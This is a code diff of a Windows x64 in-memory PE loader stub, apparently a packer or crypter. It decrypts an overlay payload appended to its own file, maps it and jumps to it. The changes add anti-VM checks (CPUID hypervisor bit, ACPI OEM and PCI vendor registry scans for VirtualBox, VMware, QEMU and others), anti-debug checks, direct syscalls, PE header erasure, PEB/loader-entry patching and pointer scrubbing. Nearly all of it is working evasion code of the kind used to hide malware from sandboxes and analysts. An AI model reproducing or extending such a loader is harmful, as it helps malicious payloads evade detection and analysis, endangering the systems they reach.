+    IF_UNLIKE (tlLn > fSz) goto LB_ret;
 
 
     /* Allocate virtual memory buffer
        to hold the complete overlay structure */
     SIZE_T dtBufSz = (SIZE_T)tlLn;
 
-    IF_NTFAIL (pNtAllocateVirtualMemory(
+    IF_NTFAIL (G_pNtAllocateVirtualMemory(
         NT_CUR_PROCESS,
         &dtBuf, 0, &dtBufSz,
         NT_ALLOC_FLG, PAGE_READWRITE
-    )) goto _ret;
+    )) goto LB_ret;
 
     /* Store overlay size at buffer start
        for unpacker parsing */
     *(PUINT32)dtBuf = tlLn;
-
 
 
     /* Reset the file offset
@@ -738,115 +767,160 @@ DEC_FUNC(const BYTE*) ReadOverLay(VOID) {
 
     /* Read the remainder of the payload from disk,
        skipping the total length header slot */
-    IF_NTFAIL (pNtReadFile(
+    IF_NTFAIL (G_pNtReadFile(
         hFile,
         NULL, NULL, NULL,
         &io,               (PBYTE)dtBuf + DAT_LEN_SZ,
         tlLn - DAT_LEN_SZ, &offS,
         NULL
-    )) FreeBuf(&dtBuf); // dtBuf is assigned NULL
+    )) FreeNtBuf(&dtBuf); // dtBuf is assigned NULL
 
-
-
-_ret:
-    IF_LIKE (hFile) pNtClose(hFile);
+LB_ret:
+    IF_LIKE (hFile) G_pNtClose(hFile);
     return (const BYTE*)dtBuf;
 }
 
 
 
 
+#if (USING_ANTI_VM)
+/* Registry subkey enumeration code-generator.
+   Opens key, loops subkeys into OutBufName (via NtEnumerateKey).
+   Emits an open for-loop — caller writes body + closing brace.
+   Goto LabelName if NtOpenKey fails (assume VM). */
+#define FOR_ENUM_REG_(                                         \
+    FuncPathInit, PathLen, PathLenChars,                       \
+    OutHandleName, OutBufName,                                 \
+    LabelName                                                  \
+)                                                              \
+WCHAR DEC_ALIGN_BUF frPathBuf__[(PathLen)];                    \
+FuncPathInit(frPathBuf__);                                     \
+                                                               \
+UNICODE_STRING frRegPath__ = {                                 \
+    .Length        = (USHORT)((PathLenChars) * sizeof(WCHAR)), \
+    .MaximumLength = (USHORT)((PathLen)      * sizeof(WCHAR)), \
+    .Buffer        = (PWSTR)frPathBuf__                        \
+};                                                             \
+OBJECT_ATTRIBUTES frRegAttr__ =                                \
+    DEC_OBJATTR_CASE_INSENSITIVE(&frRegPath__);                \
+                                                               \
+HANDLE OutHandleName = NULL;                                   \
+IF_NTFAIL (G_pNtOpenKey(&OutHandleName,                        \
+    KEY_ENUMERATE_SUB_KEYS, &frRegAttr__)                      \
+) goto LabelName;                                              \
+                                                               \
+BYTE DEC_ALIGN_BUF frEnBuf__[MAX_NAME_LEN                      \
+    + sizeof(KEY_BASIC_INFORMATION)];                          \
+ULONG frEnBufLen__;                                            \
+                                                               \
+CONST_PTR(KEY_BASIC_INFORMATION) OutBufName =                  \
+    (PKEY_BASIC_INFORMATION)frEnBuf__;                         \
+                                                               \
+FOR_LIKE (                                                     \
+    ULONG frEnIdx__ = 0,                                       \
+    !NT_FAIL(G_pNtEnumerateKey(                                \
+        OutHandleName, frEnIdx__,                              \
+        KeyBasicInformation,                                   \
+        frEnBuf__, sizeof(frEnBuf__), &frEnBufLen__            \
+    )),                                                        \
+    frEnIdx__++                                                \
+)
+
+
 /* Anti-VM Engine:
    Returns TRUE if virtual machine is DETECTED */
-#if (USING_ANTI_VM)
 DEC_FUNC(BOOLEAN) AntiVmStage(const BYTE stage) {
-    /* CPUID hypervisor present bit check */
-    IF_LIKE (stage == AVM_STAGE_CPUID) {
-        INT regs[CPUID_REG_COUNT];
+    IF_LIKE (stage == AVM_STAGE_CPUID) {//* CPUID
+        BOOLEAN hypervisor;
 
-        __cpuid(regs, CPUID_LEAF_FEATURES);
+        DEC_ASM (
+            "movl $1, %%eax\n\t" // 1. Set CPUID function 1 (Processor Info)
+            "cpuid\n\t"          // 2. Execute CPUID (fills EAX, EBX, ECX, EDX)
+            "btl $31, %%ecx\n\t" // 3. Bit test bit 31 (Hypervisor Present Bit)
 
-        return _bittest(
-            (const LONG*)&regs[CPUID_REG_ECX],
-            CPUID_HYPERVISOR_BIT
+            : "=@ccc"(hypervisor)
+            : : "cc", "rax", "rbx", "rcx", "rdx"
         );
-    }
-    /* PCI vendor enumeration via registry */
-    else IF_LIKE (stage == AVM_STAGE_PCIVEN) {
+
+        return hypervisor;
+    }//* CPUID
+
+    else IF_LIKE (stage == AVM_STAGE_ACPIOEM) {//* ACPIOEM
         BOOLEAN is_VM = TRUE;
 
+        FOR_ENUM_REG_(
+            ACPI_INIT_REG_PATH, ACPI_REG_PATH_LEN, ACPI_REG_CHARS_PATH_LEN,
+            hAcpi, pKey,
+            LB_acpi_ret
+        ) {
+            IF_LIKE (pKey->NameLength >= ACPI_ID_MIN_SZ) {
+                const UINT64 oemID =
+                    (*(PUINT64)pKey->Name) | ASCII_LOWCASE_MASK64;
 
-        WCHAR DEC_ALIGN_BUF RawPciPath[PCI_REG_PATH_LEN];
-        PCI_INIT_REG_PATH(RawPciPath);
-
-        UNICODE_STRING PciPath = {
-            .Length        = (PCI_REG_PATH_LEN - 1) * sizeof(*RawPciPath),
-            .MaximumLength =  PCI_REG_PATH_LEN      * sizeof(*RawPciPath),
-            .Buffer        = (PWSTR)RawPciPath
-        };
-        OBJECT_ATTRIBUTES attr = DEC_OBJATTR_CASE_INSENSITIVE(&PciPath);
-
-
-        HANDLE hPci = NULL;
-
-        /* Assume VM if PCI key cannot be opened */
-        IF_NTFAIL (pNtOpenKey(&hPci, KEY_ENUMERATE_SUB_KEYS, &attr))
-            goto _ret;
-
-
-        BYTE DEC_ALIGN_BUF buf[MAX_NAME_LEN + sizeof(KEY_BASIC_INFORMATION)];
-        ULONG bln;
-
-        /* Enumerate PCI keys
-           and match known VM vendor IDs */
-        FOR_LIKE (ULONG idx = 0,  TRUE,  idx++) {
-            IF_NTFAIL (pNtEnumerateKey(
-                hPci, idx,
-                KeyBasicInformation,
-                buf, sizeof(buf), &bln
-            )) break;
-
-
-            CONST_PTR(KEY_BASIC_INFORMATION) pKey =
-                (PKEY_BASIC_INFORMATION)buf;
-
-            IF_LIKE (pKey->NameLength >= PCI_MIN_ID_SZ) {
-                /* Extract vendor ID as UINT64 */
-                const UINT64 vendorID = *(PUINT64)(
-                    (PBYTE)pKey->Name + PCI_SIG_OFFSET_SZ);
-
-                switch (vendorID) {
-                    case PCI_VENID_VBOX      :
-                    case PCI_VENID_VMWARE    :
-
-                    case PCI_VENID_QEMU      :
-                    case PCI_VENID_QEMU_BRG  :
-                    case PCI_VENID_QEMU_VGA  :
-
-                    case PCI_VENID_XEN       :
-                    case PCI_VENID_HYPER_V   :
-                    case PCI_VENID_PARALLELS :
-                    /* VM vendor is detected */
-                        goto _ret;
+                switch (oemID) {
+                    case ACPI_OEM_VBOX   :
+                    case ACPI_OEM_QEMU   :
+                    case ACPI_OEM_PRLS   :
+                    case ACPI_OEM_BOCHS  :
+                    case ACPI_OEM_PTLTD  :
+                    case ACPI_OEM_BHYVE  :
+                    case ACPI_OEM_VRTUAL :
+                    case ACPI_OEM_VMWARE :
+                    /* ACPI VM OEM is detected */
+                        goto LB_acpi_ret;
                 }
             }
         }
 
+        /* No ACPI VM OEM found */
+        is_VM = FALSE;
 
-    /* No VM vendor found */
-    is_VM = FALSE;
+        LB_acpi_ret:
+            IF_LIKE (hAcpi) G_pNtClose(hAcpi);
+            return is_VM;
+    }//* ACPIOEM
 
+    else IF_LIKE (stage == AVM_STAGE_PCIVEN) {//* PCIVEN
+        BOOLEAN is_VM = TRUE;
 
-    _ret:
-        IF_LIKE (hPci) pNtClose(hPci);
-        return is_VM;
-    }
+        FOR_ENUM_REG_ (
+            PCI_INIT_REG_PATH, PCI_REG_PATH_LEN, PCI_REG_CHARS_PATH_LEN,
+            hPci, pKey,
+            LB_pci_ret
+        ) {
+            IF_LIKE (pKey->NameLength >= PCI_ID_MIN_SZ) {
+                const UINT64 venID = (*(PUINT64)(
+                    (PBYTE)pKey->Name + PCI_SIG_OFFSET_SZ
+                )) | ASCII_LOWCASE_MASK64;
+// доделать вендоры для ACPI PCI
+                switch (venID) {
+                    case PCI_VENID_VBOX      :
+                    case PCI_VENID_VMWARE    :
+                    case PCI_VENID_QEMU      :
+                    case PCI_VENID_QEMU_BRG  :
+                    case PCI_VENID_QEMU_VGA  :
+                    case PCI_VENID_XEN       :
+                    case PCI_VENID_HYPER_V   :
+                    case PCI_VENID_PARALLELS :
+                    /* PCI VM vendor is detected */
+                        goto LB_pci_ret;
+                }
+            }
+        }
+
+        /* No PCI VM vendor found */
+        is_VM = FALSE;
+
+        LB_pci_ret:
+            IF_LIKE (hPci) G_pNtClose(hPci);
+            return is_VM;
+    }//* PCIVEN
+
     /* Unknown stage interpreted as anomaly */
     return TRUE;
 }
-#endif
-
-
+#undef FOR_ENUM_REG_
+#endif /* USING_ANTI_VM */
 
 
 /* Anti-Debug Engine:
@@ -857,79 +931,86 @@ DEC_FUNC(BOOLEAN) AntiDebugStage(
     CONST_PTR(MN_PEB) peb,
     const PVOID       img
 ) {
-    /* Pre-API Raw Structures Check */
-    IF_LIKE (stage == ADB_STAGE_PREAPI) {
-        return *(volatile const BOOLEAN*)KUSER_KD_DEBUGGER_ENABLED
-               || peb->BeingDebugged
-               || peb->ProcessParameters->DebugFlags
+    IF_LIKE (stage == ADB_STAGE_PREAPI) {//* PREAPI
+        return
+            *(volatile BOOLEAN*)VA_KUSER_KD_DEBUGGER_ENABLED
+            || peb->BeingDebugged
+            || peb->ProcessParameters->DebugFlags
         ;
-    }
-    /* Native API Checks */
-    else IF_LIKE (stage == ADB_STAGE_NTAPI) {
+    }//* PREAPI
+
+    else IF_LIKE (stage == ADB_STAGE_NTAPI) {//* NTAPI
         /* Assume Debugger if cannot be queried */
         HANDLE dbg = NT_CUR_PROCESS;
 
-        pNtQueryInformationProcess(
+        G_pNtQueryInformationProcess(
             dbg, ProcessDebugPort,
             &dbg, sizeof(dbg), NULL
         );
-        IF_UNLIKE (dbg) goto _ret;
+        IF_UNLIKE (dbg) goto LB_nt_ret;
 
 
         dbg = NT_CUR_PROCESS;
 
-        IF_LIKE (pNtQueryInformationProcess(
+        IF_LIKE (G_pNtQueryInformationProcess(
             dbg, ProcessDebugObjectHandle,
             &dbg, sizeof(dbg), NULL
         ) == STATUS_PORT_NOT_SET) dbg = NULL;
 
+        LB_nt_ret: return !!dbg; // Debugging if dbg != 0
+    }//* NTAPI
 
-    _ret:
-        return !!dbg; // Debugging if dbg != 0
-    }
-    /* Memory Protection Trap Setup */
-    else IF_LIKE (stage == ADB_STAGE_GUARD) {
+    else IF_LIKE (stage == ADB_STAGE_GUARD) {//* GUARD
         PVOID  gAdr = img;
         SIZE_T gSz  = PAGE_GUARD_SIZE;
         ULONG  gOlp;
 
-        return NT_FAIL(pNtProtectVirtualMemory(
+        return NT_FAIL(G_pNtProtectVirtualMemory(
             NT_CUR_PROCESS,
             &gAdr, &gSz,
             PAGE_NOACCESS,
             &gOlp
         ));
-    }
+    }//* GUARD
+
     /* Unknown stage interpreted as anomaly */
     return TRUE;
 }
-#endif
+#endif /* USING_ANTI_DEBUG */
 
 
 
 
-/*
-/==================\
- LOADER-ENTRY-POINT
-/==================\
-*/
-NTSTATUS WINAPI Main(VOID) {
-    NTSTATUS _NtStatusExit = STATUS_SUCCESS;
+/* Terminate current process with status code,
+   Uses only in PeldrMain (ENTRY)
+   (pmStatusExit__ & LB_exit) */
+#define NT_EXIT(status) do {             \
+    pmStatusExit__ = (NTSTATUS)(status); \
+    goto LB_exit;                        \
+} while (0)
+
+
+///=====================///
+/// *-----[ENTRY]-----* ///
+///=====================///
+DEC_ATTR(noreturn) VOID WINAPI PeldrMain(VOID) {
+    NTSTATUS pmStatusExit__ = STATUS_SUCCESS;
+
     ULONGLONG AddrOfEntryPoint;
 
 {//* MAIN
-    PMN_PEB peb = GET_PTR_PEB();
+    PMN_PEB peb = (PMN_PEB)GET_PEB64_PTR();
 
 
 #if (USING_ANTI_DEBUG)
     IF_UNLIKE (AntiDebugStage(ADB_STAGE_PREAPI, peb, NULL))
         NT_EXIT(STATUS_ACCESS_VIOLATION);
-#endif
+#endif /* USING_ANTI_DEBUG */
 
 #if (USING_ANTI_VM)
     IF_UNLIKE (AntiVmStage(AVM_STAGE_CPUID))
         NT_EXIT(STATUS_NOT_SUPPORTED);
-#endif
+#endif /* USING_ANTI_VM */
 
 
 
@@ -937,11 +1018,34 @@ NTSTATUS WINAPI Main(VOID) {
         NT_EXIT(STATUS_DLL_NOT_FOUND);
 
 
+#if (USING_DIRECT_SYSCALL)
+{//* EXTRACT SYSCALL NUMBERS
+    NT_INIT_SSN(NtTerminateProcess);
+    NT_INIT_SSN(NtClose);
+
+    NT_INIT_SSN(NtAllocateVirtualMemory);
+    NT_INIT_SSN(NtProtectVirtualMemory);
+    NT_INIT_SSN(NtFreeVirtualMemory);
+
+#if (USING_ANTI_VM)
+    NT_INIT_SSN(NtOpenKey);
+    NT_INIT_SSN(NtEnumerateKey);
+#endif /* USING_ANTI_VM */
+
+    NT_INIT_SSN(NtOpenFile);
+    NT_INIT_SSN(NtReadFile);
+    NT_INIT_SSN(NtQueryInformationFile);
+
+    NT_INIT_SSN(NtQueryInformationProcess);
+}//* EXTRACT SYSCALL NUMBERS
+#endif /* USING_DIRECT_SYSCALL */
+
+
 #if (USING_ANTI_DEBUG)
 {//* Verify PEB Integrity
     PROCESS_BASIC_INFORMATION pbi;
 
-    pNtQueryInformationProcess(
+    G_pNtQueryInformationProcess(
         NT_CUR_PROCESS, ProcessBasicInformation,
         &pbi, sizeof(pbi), NULL
     );
@@ -953,12 +1057,15 @@ NTSTATUS WINAPI Main(VOID) {
 
     IF_UNLIKE (AntiDebugStage(ADB_STAGE_NTAPI, NULL, NULL))
         NT_EXIT(STATUS_ACCESS_VIOLATION);
-#endif
+#endif /* USING_ANTI_DEBUG */
 
 #if (USING_ANTI_VM)
-    IF_UNLIKE (AntiVmStage(AVM_STAGE_PCIVEN))
-        NT_EXIT(STATUS_NOT_SUPPORTED);
-#endif
+    IF_UNLIKE (
+        AntiVmStage(AVM_STAGE_ACPIOEM)
+    ||
+        AntiVmStage(AVM_STAGE_PCIVEN)
+    ) NT_EXIT(STATUS_NOT_SUPPORTED);
+#endif /* USING_ANTI_VM */
 
 
 
@@ -987,7 +1094,7 @@ NTSTATUS WINAPI Main(VOID) {
         (PE_KEY_SZ  + DAT_LEN_SZ)
     );
 
-    const UINT32 PE_EXE_SZ = max(DT_EXE_SZ, RW_EXE_SZ);
+    const UINT32 PE_EXE_SZ = MAX(DT_EXE_SZ, RW_EXE_SZ);
 
 
     const BYTE
@@ -1000,7 +1107,7 @@ NTSTATUS WINAPI Main(VOID) {
 {//* ALLOCATE DATA BUFFER
     SIZE_T bsz = (SIZE_T)PE_EXE_SZ;
 
-    IF_NTFAIL (pNtAllocateVirtualMemory(
+    IF_NTFAIL (G_pNtAllocateVirtualMemory(
         NT_CUR_PROCESS,
         &buf, 0, &bsz,
         NT_ALLOC_FLG, PAGE_READWRITE
@@ -1014,7 +1121,7 @@ NTSTATUS WINAPI Main(VOID) {
     );
 
     /* Release unpacked file data buffer */
-    FreeBuf((PVOID*)&PE_DAT);
+    FreeNtBuf((PVOID*)&PE_DAT);
 }//* ALLOCATE DATA BUFFER
 
 
@@ -1022,19 +1129,28 @@ NTSTATUS WINAPI Main(VOID) {
     CONST_PTR(IMAGE_NT_HEADERS64) hdNt =
         RVA(PIMAGE_NT_HEADERS64, buf, DOS_LFANEW(buf));
 
-    CONST_PTR(IMAGE_OPTIONAL_HEADER64) hdOpt =
-        &hdNt->OptionalHeader;
+    CONST_PTR(IMAGE_FILE_HEADER)       hdFl  = &hdNt->FileHeader;
+    CONST_PTR(IMAGE_OPTIONAL_HEADER64) hdOpt = &hdNt->OptionalHeader;
 
 
-    const BOOLEAN IS_DLL_IMAGE = PE_IS_DLL(&hdNt->FileHeader);
+    const BOOLEAN imgNoReloc = IMAGE_NO_RELOC(hdFl);
+    const BOOLEAN imgIsDll   = IMAGE_IS_DLL(hdFl);
 
+    /* Skip guard page for no-reloc images to keep exact ImageBase */
 
-
-    PVOID img = NULL;
+    PVOID img;
 {//* ALLOCATE IMAGE
-    SIZE_T isz = (SIZE_T)(PAGE_GUARD_SIZE + hdOpt->SizeOfImage);
+    SIZE_T isz = (SIZE_T)hdOpt->SizeOfImage;
 
-    IF_NTFAIL (pNtAllocateVirtualMemory(
+    IF_UNLIKE (imgNoReloc) {
+        img = (PVOID)hdOpt->ImageBase;
+    }
+    else {
+        img  = NULL;
+        isz += PAGE_GUARD_SIZE;
+    }
+
+    IF_NTFAIL (G_pNtAllocateVirtualMemory(
         NT_CUR_PROCESS,
         &img, 0, &isz,
         NT_ALLOC_FLG, PAGE_READWRITE
@@ -1042,15 +1158,14 @@ NTSTATUS WINAPI Main(VOID) {
 }//* ALLOCATE IMAGE
 
 
-#if (USING_ANTI_DEBUG)
-    IF_UNLIKE (AntiDebugStage(ADB_STAGE_GUARD, NULL, img))
-        NT_EXIT(STATUS_ACCESS_VIOLATION);
-#endif
-
-
-
     /* Advance past guard page to image base */
-    img = RVA(PVOID, img, PAGE_GUARD_SIZE);
+    IF_LIKE (!imgNoReloc) {
+        #if (USING_ANTI_DEBUG)
+            (VOID)AntiDebugStage(ADB_STAGE_GUARD, NULL, img);
+        #endif /* USING_ANTI_DEBUG */
+
+        img = RVA(PVOID, img, PAGE_GUARD_SIZE);
+    }
 
 
     CopyImageData(img, buf, hdNt);
@@ -1065,19 +1180,15 @@ NTSTATUS WINAPI Main(VOID) {
     InitImageSecurityCookie(img, hdOpt);
 
 
-    /* Update PEB with new image base */
-    peb->ImageBaseAddress = img;
-
-
 
 #if (USING_ERASE_PE_HEADERS)
 {//* ERASE PE HEADERS
-    PIMAGE_NT_HEADERS64 _nt =
+    CONST_PTR(IMAGE_NT_HEADERS64) erHdNt__ =
         RVA(PIMAGE_NT_HEADERS64, img, DOS_LFANEW(img));
 
-    ZEROS(img, _nt->OptionalHeader.SizeOfHeaders);
+    REP_STOSB_ZEROS(img, erHdNt__->OptionalHeader.SizeOfHeaders);
 }//* ERASE PE HEADERS
-#endif
+#endif /* USING_ERASE_PE_HEADERS */
 
 
 
@@ -1089,69 +1200,85 @@ NTSTATUS WINAPI Main(VOID) {
     AddrOfEntryPoint = RVA(ULONGLONG, img, hdOpt->AddressOfEntryPoint);
 
 
+    /* Update PEB/Ldr with new image metadata (for EXE only) */
+    IF_LIKE (!imgIsDll) {
+        peb->ImageBaseAddress = img;
+
+        const PMN_LDR_DATA_TABLE_ENTRY ldrEnt = CONTAINING_RECORD(
+            peb->Ldr->InMemoryOrderModuleList.Flink,
+            MN_LDR_DATA_TABLE_ENTRY, InMemoryOrderLinks
+        );
+
+        ldrEnt->DllBase     = img;
+        ldrEnt->EntryPoint  = (PVOID)AddrOfEntryPoint;
+        ldrEnt->SizeOfImage = (ULONG)hdOpt->SizeOfImage;
+    }
+
+
     ExecuteImageTLS(img, hdOpt);
 
 
 
     /* Release unpacked image buffer */
-    FreeBuf(&buf);
+    FreeNtBuf(&buf);
 
 
     /* Scrub resolved function pointers from memory */
 
-    pNtClose                   = NULL;
+    G_pNtClose                   = NULL;
 
-    pNtAllocateVirtualMemory   = NULL;
-    pNtProtectVirtualMemory    = NULL;
-    pNtFreeVirtualMemory       = NULL;
+    G_pNtAllocateVirtualMemory   = NULL;
+    G_pNtProtectVirtualMemory    = NULL;
+    G_pNtFreeVirtualMemory       = NULL;
 
 #if (USING_ANTI_VM)
-    pNtOpenKey                 = NULL;
-    pNtEnumerateKey            = NULL;
-#endif
+    G_pNtOpenKey                 = NULL;
+    G_pNtEnumerateKey            = NULL;
+#endif /* USING_ANTI_VM */
 
-    pNtOpenFile                = NULL;
-    pNtReadFile                = NULL;
-    pNtQueryInformationFile    = NULL;
+    G_pNtOpenFile                = NULL;
+    G_pNtReadFile                = NULL;
+    G_pNtQueryInformationFile    = NULL;
 
-    pNtQueryInformationProcess = NULL;
+    G_pNtQueryInformationProcess = NULL;
 
-    pLdrLoadDll                = NULL;
-    pLdrGetProcedureAddress    = NULL;
-    pRtlAddFunctionTable       = NULL;
+    G_pLdrLoadDll                = NULL;
+    G_pLdrGetProcedureAddress    = NULL;
+    G_pRtlAddFunctionTable       = NULL;
 
 
 
     /* Call DllMain for DLL images */
-    IF_UNLIKE (IS_DLL_IMAGE) NT_EXIT((
+    IF_UNLIKE (imgIsDll) NT_EXIT((
 
-        ((DllMain_t)AddrOfEntryPoint)(
+        ((DllMain)AddrOfEntryPoint)(
             (HINSTANCE)img, DLL_PROCESS_ATTACH, NULL)
 
     )? STATUS_SUCCESS : STATUS_DLL_INIT_FAILED);
 
 
 
-    pNtTerminateProcess = NULL;
+    G_pNtTerminateProcess = NULL;
 }//* MAIN
 
     /* Transfer control to the loaded executable */
-    __asm__ volatile (
+    DEC_ASM (
         "andq $-16, %%rsp\n\t" // Align stack to 16-byte boundary
         "subq $40,  %%rsp\n\t" // Reserve 32-byte shadow space + 8 for alignment
 
-        "movq %0, %%rax\n\t"   // Move entry point address
-        "jmpq *%%rax\n\t"      // Jump to the loaded image entry point
+        "jmpq *%0\n\t"         // Jump to the loaded image entry point
 
         : : "r"(AddrOfEntryPoint)
-        : "memory", "cc", "rax"
+        : "memory", "cc"
     );
 
+LB_exit:
+    IF_LIKE (G_pNtTerminateProcess)
+        (VOID)G_pNtTerminateProcess(NT_CUR_PROCESS, pmStatusExit__);
 
+    /* Never reached on normal exit
+       (traps on NULL or any return) */
 
-_exit:
-    IF_LIKE (pNtTerminateProcess)
-        pNtTerminateProcess(NT_CUR_PROCESS, _NtStatusExit);
-
-    return _NtStatusExit;
-}
+    ILLINSTRUCT_();
+    UNREACHABLE_();
+} /* End of PeldrMain (ENTRY) */
